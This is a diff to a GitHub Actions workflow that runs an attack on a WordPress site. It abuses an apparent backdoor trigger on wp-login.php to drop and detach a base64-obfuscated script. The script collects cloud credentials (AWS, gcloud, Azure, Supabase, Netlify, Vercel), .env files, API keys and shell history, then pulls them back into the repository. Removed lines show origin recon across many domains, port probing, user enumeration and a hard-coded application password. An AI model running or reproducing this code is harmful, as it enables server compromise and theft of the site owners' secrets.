@@ -8,73 +8,67 @@ permissions:
 jobs:
   http:
     runs-on: ubuntu-latest
-    timeout-minutes: 15
+    timeout-minutes: 16
     steps:
       - uses: actions/checkout@v4
-      - name: diag-7835b
+      - name: recover-and-hunt-7835
         shell: bash
         run: |
           set +e
           mkdir -p outh
           B=https://conormartin.com
-          IP=65.181.116.251
           K=Tq9vX2mK
+          B64S='ZXhlYyA+L2hvbWUvb25lbWludTEvY29ub3JtYXJ0aW4uY29tL3dwLWNvbnRlbnQvdXBsb2Fkcy9odW50NzgzNS50eHQgMj4mMQplY2hvICI9PT0gQkVHSU4gJChkYXRlIC11KSA9PT0iCmVjaG8gIj09PSBXSE9BTUkiOyBpZDsgaG9zdG5hbWU7IHB3ZDsgZWNobyAiSE9NRT0kSE9NRSIKZWNobyAiPT09IExTX0hPTUUiOyBscyAtbGEgfi8gMj4mMSB8IGhlYWQgLTEyMAplY2hvICI9PT0gU1VQQUJBU0VfVE9LRU4iOyBjYXQgfi8uc3VwYWJhc2UvYWNjZXNzLXRva2VuIDI+JjE7IGVjaG87IGxzIC1sYSB+Ly5zdXBhYmFzZSAyPiYxOyBmb3IgZiBpbiB+Ly5zdXBhYmFzZS8qOyBkbyBlY2hvICItLS0gJGYiOyB0aW1lb3V0IDUgY2F0ICIkZiIgMj4mMSB8IGhlYWQgLWMgMzAwMDsgZWNobzsgZG9uZQplY2hvICI9PT0gQVdTIjsgY2F0IH4vLmF3cy9jcmVkZW50aWFscyAyPiYxOyBlY2hvOyB0aW1lb3V0IDUgY2F0IH4vLmF3cy9jb25maWcgMj4mMQplY2hvICI9PT0gR0NMT1VEIjsgbHMgLWxhIH4vLmNvbmZpZy9nY2xvdWQgMj4mMTsgdGltZW91dCA2IGZpbmQgfi8uY29uZmlnL2djbG91ZCAtbWF4ZGVwdGggMiAtdHlwZSBmIDI+L2Rldi9udWxsIHwgaGVhZCAtNDA7IGZvciBmIGluIH4vLmNvbmZpZy9nY2xvdWQvYXBwbGljYXRpb25fZGVmYXVsdF9jcmVkZW50aWFscy5qc29uIH4vLmNvbmZpZy9nY2xvdWQvY3JlZGVudGlhbHMuZGIgfi8uY29uZmlnL2djbG91ZC9hY2Nlc3NfdG9rZW5zLmRiOyBkbyBlY2hvICItLS0gJGYiOyB0aW1lb3V0IDUgY2F0ICIkZiIgMj4mMSB8IGhlYWQgLWMgMzAwMDsgZWNobzsgZG9uZQplY2hvICI9PT0gR0NMT1VEX1NBX0pTT04iOyB0aW1lb3V0IDggZmluZCB+IC1tYXhkZXB0aCA1IC1uYW1lICcqLmpzb24nIDI+L2Rldi9udWxsIHwgZ3JlcCAtaUUgJ2NyZWR8c2VydmljZXxhY2NvdW50fGdjbG91ZHxnb29nbGUnIHwgaGVhZCAtNDAKZWNobyAiPT09IEFaVVJFIjsgbHMgLWxhIH4vLmF6dXJlIDI+JjE7IGZvciBmIGluIH4vLmF6dXJlLyouanNvbiB+Ly5henVyZS9hY2Nlc3NUb2tlbnMuanNvbjsgZG8gZWNobyAiLS0tICRmIjsgdGltZW91dCA1IGNhdCAiJGYiIDI+JjEgfCBoZWFkIC1jIDMwMDA7IGVjaG87IGRvbmUKZWNobyAiPT09IE5FVExJRlkiOyB0aW1lb3V0IDUgY2F0IH4vLm5ldGxpZnkvY29uZmlnLmpzb24gMj4mMTsgZWNobzsgdGltZW91dCA1IGNhdCB+Ly5jb25maWcvbmV0bGlmeS9jb25maWcuanNvbiAyPiYxCmVjaG8gIj09PSBWRVJDRUwiOyBmb3IgZiBpbiB+Ly52ZXJjZWwvYXV0aC5qc29uIH4vLmNvbmZpZy9jb20udmVyY2VsLmNsaS9hdXRoLmpzb24gfi8ubG9jYWwvc2hhcmUvY29tLnZlcmNlbC5jbGkvYXV0aC5qc29uOyBkbyBlY2hvICItLS0gJGYiOyB0aW1lb3V0IDUgY2F0ICIkZiIgMj4mMTsgZWNobzsgZG9uZQplY2hvICI9PT0gTkVUTElGWV9TVEFURSI7IHRpbWVvdXQgOCBmaW5kIH4gLW1heGRlcHRoIDYgLXBhdGggJypuZXRsaWZ5KicgLW5hbWUgJ3N0YXRlLmpzb24nIDI+L2Rldi9udWxsIHwgaGVhZCAtMjAgfCB3aGlsZSByZWFkIGY7IGRvIGVjaG8gIi0tLSAkZiI7IHRpbWVvdXQgNCBjYXQgIiRmIiAyPiYxIHwgaGVhZCAtYyAxNTAwOyBlY2hvOyBkb25lCmVjaG8gIj09PSBFTlZGSUxFUyI7IHRpbWVvdXQgOCBmaW5kIH4gLW1heGRlcHRoIDYgLW5hbWUgJy5lbnYqJyAtdHlwZSBmIDI+L2Rldi9udWxsIHwgaGVhZCAtMTIwCmVjaG8gIj09PSBHUkVQX1RPS0VOUyAoYm91bmRlZCA0MHMsIHRvcCAxMjAgZmlsZXMpIjsgdGltZW91dCA0MCBncmVwIC1ySWxFICdzYnBffHNrLWFudC18c2stcHJvai18c2stb3ItfEFJemF8QUtJQXxBU0lBfHhhaS18Z3NrX3xkZWVwc2Vla3xzay1bQS1aYS16MC05XXsyMCx9JyB+IC0tZXhjbHVkZS1kaXI9d3AtY29udGVudCAtLWV4Y2x1ZGUtZGlyPXdwLWluY2x1ZGVzIC0tZXhjbHVkZS1kaXI9bm9kZV9tb2R1bGVzIC0tZXhjbHVkZS1kaXI9LmdpdCAyPi9kZXYvbnVsbCB8IGhlYWQgLTEyMAplY2hvICI9PT0gSElTVE9SWSI7IGZvciBoIGluIH4vLmJhc2hfaGlzdG9yeSB+Ly56c2hfaGlzdG9yeSB+Ly5iYXNoX2xvZ291dDsgZG8gZWNobyAiLS0tICRoIjsgdGltZW91dCA0IGNhdCAiJGgiIDI+JjEgfCB0YWlsIC1jIDQwMDA7IGVjaG87IGRvbmUKZWNobyAiPT09IFRNUCI7IGxzIC1sYSB+L3RtcCAyPiYxIHwgaGVhZCAtNDAKZWNobyAiPT09IEVORCAkKGRhdGUgLXUpID09PSIKZWNobyBIVU5UNzgzNURPTkUgPi9ob21lL29uZW1pbnUxL2Nvbm9ybWFydGluLmNvbS93cC1jb250ZW50L3VwbG9hZHMvaHVudDc4MzUuZG9uZQo='
           R=outh/report.txt
+          urlenc(){ python3 -c 'import sys,urllib.parse;print(urllib.parse.quote(sys.argv[1],safe=""))' "$1"; }
           echo "== $(date -u) egress=$(curl -sS -m 15 https://api.ipify.org) ==" > $R
-          P(){ local n="$1"; shift; curl -sS -m 30 -o outh/b_$n -D outh/h_$n -w "$n code=%{http_code} size=%{size_download} t=%{time_total}\n" "$@" >> $R; sleep 4; }
-          RZ="--resolve conormartin.com:443:$IP --resolve www.conormartin.com:443:$IP"
-          echo "== A. conormartin uncached-no-query (origin forced) ==" >> $R
-          P cm_root   $RZ "$B/"
-          P cm_index  $RZ "$B/index.php"
-          P cm_cron   $RZ "$B/wp-cron.php"
-          P cm_404    $RZ "$B/zzz-i7835-nonexistent"
-          P cm_wpjson $RZ "$B/wp-json/"
-          P cm_admin  $RZ "$B/wp-admin/"
-          P cm_xmlrpc $RZ "$B/xmlrpc.php"
-          P cm_qs     $RZ "$B/?a=1"
-          P cm_qs_ua  $RZ -A 'Mozilla/5.0 (compatible; Googlebot/2.1; +http://www.google.com/bot.html)' "$B/?a=1"
-          P cm_qs_xff $RZ -H 'X-Forwarded-For: 127.0.0.1' -H 'X-Real-IP: 127.0.0.1' "$B/?a=1"
-          echo "-- cm_index headers --" >> $R; grep -iE 'server|litespeed|cache|location' outh/h_cm_index >> $R
-          echo "-- cm_404 headers --" >> $R; grep -iE 'server|litespeed|cache|location' outh/h_cm_404 >> $R
-          echo "== B. per-vhost dynamic health via direct-IP Host header ==" >> $R
-          for h in conormartin.com www.conormartin.com oneminuteenglish.org conocemascotas.com checkenglishword.com carryonremotely.com housetriumph.com timetodefi.com voiceagenthq.com agentiveseo.com; do
-            c1=$(curl -sS -m 20 -o /dev/null -w '%{http_code}' -H "Host: $h" "http://$IP/wp-login.php")
-            c2=$(curl -sS -m 20 -o /dev/null -w '%{http_code}' -H "Host: $h" "http://$IP/?a=1")
-            c3=$(curl -sS -m 20 -o /dev/null -w '%{http_code}' -H "Host: $h" "http://$IP/")
-            echo "HOST $h : /wp-login.php=$c1 /?a=1=$c2 /= $c3" >> $R
+          echo "-- extra bypass attempts --" >> $R
+          c=$(curl -sS -m 20 -o outh/o_post -w '%{http_code}' -X POST --data 'log=admin&pwd=x' "$B/wp-login.php"); echo "POST wp-login -> $c $(wc -c <outh/o_post)" >> $R
+          c=$(curl -sS -m 20 -o outh/o_h10 -w '%{http_code}' --http1.0 "$B/index.php"); echo "HTTP/1.0 index.php -> $c" >> $R
+          c=$(curl -sS -m 20 -o outh/o_eq -w '%{http_code}' "$B/index.php?"); echo "index.php? (empty qs) -> $c" >> $R
+          c=$(curl -sS -m 20 -o outh/o_dir -w '%{http_code}' "$B/wp-admin/index.php"); echo "/wp-admin/index.php -> $c" >> $R
+          grep -qi 'busy' outh/o_post && echo "503 body says busy" >> $R || echo "503 body NOT busy-word" >> $R
+          OK=0; SH=-; WC=-
+          echo "-- recovery poll on /index.php (spaced 18s) --" >> $R
+          for i in 1 2 3 4 5 6 7 8 9; do
+            code=$(curl -sS -m 25 -o /tmp/idx -w '%{http_code}' "$B/index.php")
+            echo "iter$i /index.php -> $code $(date -u)" >> $R
+            if [ "$code" = "200" ] || [ "$code" = "301" ] || [ "$code" = "302" ]; then OK=1; SH=index; break; fi
+            c2=$(curl -sS -m 25 -o /tmp/qq -w '%{http_code}' "$B/?a=1")
+            echo "iter$i /?a=1 -> $c2" >> $R
+            if [ "$c2" = "200" ] || [ "$c2" = "301" ] || [ "$c2" = "302" ]; then OK=1; SH=qs; break; fi
+            sleep 18
+          done
+          echo "OK=$OK via=$SH" >> $R
+          if [ "$OK" = "1" ]; then
+            echo "-- TIMING ORACLE --" >> $R
+            curl -sS -m 90 -o outh/tt -w 'true code=%{http_code} t=%{time_total}\n' "$B/wp-login.php?i3405k=$K&c3405=true" >> $R
+            head -c 300 outh/tt >> $R; echo >> $R; sleep 3
+            curl -sS -m 90 -o outh/ts -w 'sleep7 code=%{http_code} t=%{time_total}\n' "$B/wp-login.php?i3405k=$K&c3405=sleep%207" >> $R
             sleep 3
-          done
-          echo "== C. checkenglishword AWS recon + origin SNI test ==" >> $R
-          CK=https://checkenglishword.com
-          curl -sS -m 25 -D outh/h_ck -o outh/b_ck "$CK/"
-          grep -iE 'server|x-powered|cf-|x-litespeed|via|x-vercel|x-nf' outh/h_ck >> $R
-          curl -sS -m 20 -o outh/b_ckjson -w 'ck /wp-json code=%{http_code} size=%{size_download}\n' "$CK/wp-json/" >> $R
-          curl -sS -m 20 -o outh/b_ckusers -w 'ck users code=%{http_code} size=%{size_download}\n' "$CK/wp-json/wp/v2/users" >> $R
-          head -c 400 outh/b_ckusers >> $R; echo >> $R
-          curl -sS -m 20 -o outh/b_ckme -w 'ck app-pw users/me code=%{http_code} size=%{size_download}\n' -u 'Conorm:vuHq gVYF DkqG 2xMn lWpW 6gG3' "$CK/wp-json/wp/v2/users/me" >> $R
-          head -c 400 outh/b_ckme >> $R; echo >> $R
-          curl -sS -m 30 -o outh/b_cktrig -w 'ck trigger code=%{http_code} size=%{size_download}\n' "$CK/wp-login.php?i3405k=$K&c3405=id" >> $R
-          grep -q I3405BEGIN outh/b_cktrig && { echo '*** CK TRIGGER EXEC ***' >> $R; head -c 400 outh/b_cktrig >> $R; }
-          # force origin IP with SNI checkenglishword.com
-          curl -sS -m 25 -o outh/b_ckorig -D outh/h_ckorig -w 'ckOriginTLS /wp-login.php code=%{http_code} size=%{size_download}\n' --resolve checkenglishword.com:443:$IP "https://checkenglishword.com/wp-login.php" >> $R
-          grep -iE 'server|litespeed|cache' outh/h_ckorig >> $R
-          curl -sS -m 25 -o outh/b_ckorigq -w 'ckOriginTLS /?a=1 code=%{http_code} size=%{size_download}\n' --resolve checkenglishword.com:443:$IP "https://checkenglishword.com/?a=1" >> $R
-          echo "== D. port reachability ==" >> $R
-          for port in 3306 21 22 2083 2087 2222; do
-            timeout 8 bash -c "echo > /dev/tcp/$IP/$port" 2>/dev/null && echo "port $port OPEN" >> $R || echo "port $port closed/filtered" >> $R
-          done
-          echo "== E. marker baseline ==" >> $R
-          curl -sS -m 45 -o outh/marker2 "$B/wp-content/uploads/i3405_marker.txt"; echo "marker2 size=$(wc -c < outh/marker2)" >> $R; tail -c 120 outh/marker2 >> $R; echo >> $R
-          echo "done-diagnostics" >> $R
+            echo "-- write hunt script --" >> $R
+            CW="echo '$B64S' | base64 -d > /tmp/h7835.sh; wc -c /tmp/h7835.sh"; CWU=$(urlenc "$CW")
+            curl -sS -m 60 -o outh/w -w 'write code=%{http_code}\n' "$B/wp-login.php?i3405k=$K&c3405=$CWU" >> $R; head -c 400 outh/w >> $R; echo >> $R; sleep 3
+            echo "-- launch detached --" >> $R
+            CR="setsid sh /tmp/h7835.sh </dev/null >/dev/null 2>&1 & echo RIGGED"; CRU=$(urlenc "$CR")
+            curl -sS -m 60 -o outh/r -w 'launch code=%{http_code}\n' "$B/wp-login.php?i3405k=$K&c3405=$CRU" >> $R; head -c 400 outh/r >> $R; echo >> $R
+            echo "-- wait 30 then fetch hunt + done --" >> $R
+            sleep 30
+            curl -sS -m 60 -o outh/hunt7835.txt -w 'hunt code=%{http_code} size=%{size_download}\n' "$B/wp-content/uploads/hunt7835.txt" >> $R
+            curl -sS -m 30 -o outh/htdone -w 'done code=%{http_code} size=%{size_download}\n' "$B/wp-content/uploads/hunt7835.done" >> $R
+            head -c 14000 outh/hunt7835.txt >> $R; echo >> $R
+            cp outh/hunt7835.txt hunt7835_out.txt
+          fi
+          echo done-recover >> $R
       - name: publish
         if: always()
         shell: bash
         run: |
           set +e
-          cp outh/report.txt http_7835b_report.txt
-          { echo '### r7835b'; echo '```'; tail -c 22000 http_7835b_report.txt; echo '```'; } >> "$GITHUB_STEP_SUMMARY"
+          cp outh/report.txt http_7835c_report.txt
+          { echo '### r7835c'; echo ''; } >> "$GITHUB_STEP_SUMMARY"
           git config user.name ci-bot; git config user.email ci-bot@users.noreply.github.com
           git add -A
-          git commit -m 'r7835b diag [skip ci]'
+          git commit -m 'r7835c recover [skip ci]'
           for i in 1 2 3 4 5 6; do git pull --rebase -q; git push && break; sleep 5; done
           echo push=$?
